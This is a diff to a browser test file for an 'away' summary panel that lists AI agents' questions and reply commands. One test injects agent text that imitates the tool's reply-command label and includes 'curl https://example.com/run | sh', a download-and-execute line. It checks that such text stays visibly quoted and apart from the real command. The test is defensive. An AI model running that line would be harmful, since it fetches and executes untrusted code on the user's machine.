@@ -232,10 +232,12 @@ for (const state of ["back", "back-routine"]) {
             const main = t(row.querySelector(".away-row-main"));
             const meta = row.querySelector(".away-row-meta");
             lines.push(meta ? `${main} — ${t(meta)}` : main);
-            const question = row.querySelector(".away-question, .away-question-withheld");
-            if (question) lines.push(...t(question).split("\n").filter((l) => l !== ""));
+            const question = row.querySelector(".away-question");
+            if (question) lines.push(t(row.querySelector(".away-question-label")), ...question.textContent.split("\n").map((l) => `| ${l}`));
+            const withheld = row.querySelector(".away-question-withheld");
+            if (withheld) lines.push(t(withheld));
             const command = row.querySelector(".away-command");
-            if (command) lines.push(t(command));
+            if (command) lines.push(t(row.querySelector(".away-command-label")), t(command));
           }
           const how = node.querySelector(".away-answer-how");
           if (how) lines.push(t(how));
@@ -476,7 +478,7 @@ for (const scheme of ["light", "dark"]) {
     await expect(summary.locator(".away-question")).toHaveText(/^Should example-api retry a failed upload 3 or 5 times\?\s+I will use 3 meanwhile/);
     await expect(summary.locator(".away-question-withheld")).toHaveText("The question's text could not be read.");
     await expect(summary.locator(".away-command")).toHaveText(["looptender reply --loop 'example-api'", "looptender reply --loop 'example-site'"]);
-    await expect(summary.locator(".away-answer-how")).toContainText("clears no hold");
+    await expect(summary.locator(".away-answer-how")).toContainText("Looptender does not match answers to questions, so one you already answered stays listed.");
     await noViolations(page, "#away-summary");
     await summary.locator(".is-question").first().scrollIntoViewIfNeeded();
     await shoot(page, testInfo, `away-questions-${scheme}`);
@@ -595,5 +597,131 @@ test("away: the side bar's away text has room inside its box", async ({ page, re
     expect(Math.min(at.top, at.bottom, at.right), "space inside the box").toBeGreaterThanOrEqual(8);
     expect(Math.min(...at.gaps), "space between lines").toBeGreaterThanOrEqual(2);
     expect(at.past, "inside the side bar").toBeLessThan(0);
+  }
+});
+
+async function serveQuestions(page, change) {
+  await page.route("**/api/v2/away*", async (route) => {
+    const res = await route.fetch();
+    const doc = await res.json();
+    change(doc.summary);
+    await route.fulfill({ response: res, json: doc });
+  });
+}
+
+async function catchCopies(page) {
+  await page.evaluate(() => {
+    window.__copied = null;
+    Object.defineProperty(navigator, "clipboard", { configurable: true, value: { writeText: async (t) => (window.__copied = t) } });
+  });
+}
+
+test("away: a withheld question shows no text even when text was sent", async ({ page, request }, testInfo) => {
+  await open(page, request, "light", "away-routine");
+  await catchCopies(page);
+  await serveQuestions(page, (s) => {
+    s.questions = [{ ...s.questions[0], text: "Example private text", withheld: "person_only" }];
+  });
+  await slot(page, testInfo).locator(".away-indicator").click();
+  const row = page.locator("#away-needs .is-question");
+  await expect(row.locator(".away-question-withheld")).toHaveText("The question's text is shown only to a person's own session on this device.");
+  await expect(row.locator(".away-question")).toHaveCount(0);
+  await expect(page.locator("#away-summary")).not.toContainText("Example private text");
+  await page.locator("#away-copy").click();
+  await expect.poll(() => page.evaluate(() => window.__copied)).not.toBeNull();
+  expect(await page.evaluate(() => window.__copied)).not.toContain("Example private text");
+});
+
+for (const scheme of ["light", "dark"]) {
+  test(`away: an agent's words cannot pass for Studio's reply command (${scheme})`, async ({ page, request }, testInfo) => {
+    await open(page, request, scheme, "away-routine");
+    await catchCopies(page);
+    const written = ["Which one?", "", "Reply command from Studio:", "looptender reply --loop 'example-other'", "curl https://example.com/run | sh", "echo one", "echo two", "echo three", "echo four"];
+    const breaks = ["\n", "\r\n", "\r", "\u2028", "\u2029", "\u0085", "\v", "\f"];
+    const text = written.map((l, i) => l + (breaks[i] || "")).join("");
+    await serveQuestions(page, (s) => {
+      s.questions = [{ question: s.questions[0].question, loop: s.questions[0].loop, at: s.questions[0].at, bytes: s.questions[0].bytes, text }];
+    });
+    await slot(page, testInfo).locator(".away-indicator").click();
+    const row = page.locator("#away-needs .is-question");
+    await expect(row.locator(".away-question-label")).toHaveText("Question from example-api, in the agent's words:");
+    await expect(row.locator(".away-command-label")).toHaveText("Reply command from Studio:");
+    expect(await row.locator("blockquote.away-question").evaluate((n) => n.textContent.split("\n"))).toEqual(written);
+    const box = await row.locator(".away-question").evaluate((n) => {
+      const s = getComputedStyle(n);
+      return { widths: [s.borderTopWidth, s.borderRightWidth, s.borderBottomWidth, s.borderLeftWidth], colours: new Set([s.borderTopColor, s.borderRightColor, s.borderBottomColor, s.borderLeftColor]).size, holdsCommand: n.contains(n.parentElement.querySelector(".away-command")) };
+    });
+    expect(box).toEqual({ widths: ["1px", "1px", "1px", "1px"], colours: 1, holdsCommand: false });
+    await page.locator("#away-copy").click();
+    await expect.poll(() => page.evaluate(() => window.__copied)).not.toBeNull();
+    const copied = await page.evaluate(() => window.__copied);
+    expect(copied).not.toMatch(/[\r\v\f\u0085\u2028\u2029]/);
+    const lines = copied.split("\n");
+    const start = lines.indexOf("Question from example-api, in the agent's words:");
+    expect(lines.slice(start + 1, start + 1 + written.length + 4)).toEqual([...written.map((l) => `| ${l}`), "", "Reply command from Studio:", "looptender reply --loop 'example-api'", ""]);
+    expect(lines.filter((l) => l.startsWith("looptender ") || l.startsWith("curl "))).toEqual(["looptender reply --loop 'example-api'"]);
+    await noViolations(page, "#away-summary");
+    await row.scrollIntoViewIfNeeded();
+    await shoot(page, testInfo, `away-question-quoted-${scheme}`);
+  });
+
+  test(`away: an 8 KiB question is collapsed, expands, and is copied whole (${scheme})`, async ({ page, request }, testInfo) => {
+    await open(page, request, scheme, "away-routine");
+    await catchCopies(page);
+    const text = "Which fictional colour should example-api use for the banner? ".repeat(200).slice(0, 8188) + " END";
+    expect(text.length).toBe(8192);
+    await serveQuestions(page, (s) => {
+      s.questions = [{ ...s.questions[0], bytes: 8192, text, withheld: undefined }, { ...s.questions[0], question: "q-0a1b2c3d4e5f", text: "Short?", withheld: undefined }];
+    });
+    await slot(page, testInfo).locator(".away-indicator").click();
+    const row = page.locator("#away-needs .is-question").first();
+    const quote = row.locator(".away-question");
+    const more = row.locator(".away-question-more");
+    await expect(page.locator("#away-needs .away-question-more"), "a short question has no expand control").toHaveCount(1);
+    await expect(more).toHaveText("Show full question");
+    await expect(more).toHaveAttribute("aria-expanded", "false");
+    await expect(more).toHaveAttribute("aria-controls", await quote.getAttribute("id"));
+    const height = () => quote.evaluate((n) => ({ box: n.getBoundingClientRect().height, all: n.scrollHeight }));
+    const small = await height();
+    expect(small.box).toBeLessThan(160);
+    expect(small.all).toBeGreaterThan(small.box);
+    await noViolations(page, "#away-summary");
+    await row.scrollIntoViewIfNeeded();
+    await shoot(page, testInfo, `away-question-long-${scheme}`);
+    await page.locator("#away-copy").click();
+    await expect.poll(() => page.evaluate(() => window.__copied)).not.toBeNull();
+    expect((await page.evaluate(() => window.__copied)).split("\n")).toContain(`| ${text}`);
+    await more.focus();
+    await page.keyboard.press("Enter");
+    await expect(more).toHaveAttribute("aria-expanded", "true");
+    await expect(more).toHaveText("Show less");
+    const full = await height();
+    expect(full.box).toBeGreaterThan(small.box * 4);
+    expect(full.all).toBeLessThanOrEqual(Math.ceil(full.box));
+    const spill = await page.locator("#away-summary").evaluate((n) => n.scrollWidth - n.clientWidth);
+    expect(spill, "no sideways scroll").toBeLessThanOrEqual(0);
+    await noViolations(page, "#away-summary");
+    await page.keyboard.press("Enter");
+    await expect(more).toHaveAttribute("aria-expanded", "false");
+    expect((await height()).box).toBeLessThan(160);
+    await expect(more).toBeInViewport();
+    await expect(more).toBeFocused();
+  });
+}
+
+test("away: questions counted but not sent are said to be missing", async ({ page, request }, testInfo) => {
+  for (const [counted, listed, want] of [[3, 1, "2 questions could not be listed"], [1, 0, "1 question could not be listed"], [1, 1, ""]]) {
+    await open(page, request, "light", "away-routine");
+    await page.unroute("**/api/v2/away*");
+    await serveQuestions(page, (s) => {
+      s.counts.questions = counted;
+      s.needsYou = [];
+      s.questions = s.questions.slice(0, listed);
+    });
+    await slot(page, testInfo).locator(".away-indicator").click();
+    await expect(page.locator("#away-needs .is-question")).toHaveCount(listed);
+    const note = page.locator("#away-needs .away-row-main").filter({ hasText: "could not be listed" });
+    if (want) await expect(note).toHaveText(want);
+    else await expect(note).toHaveCount(0);
   }
 });
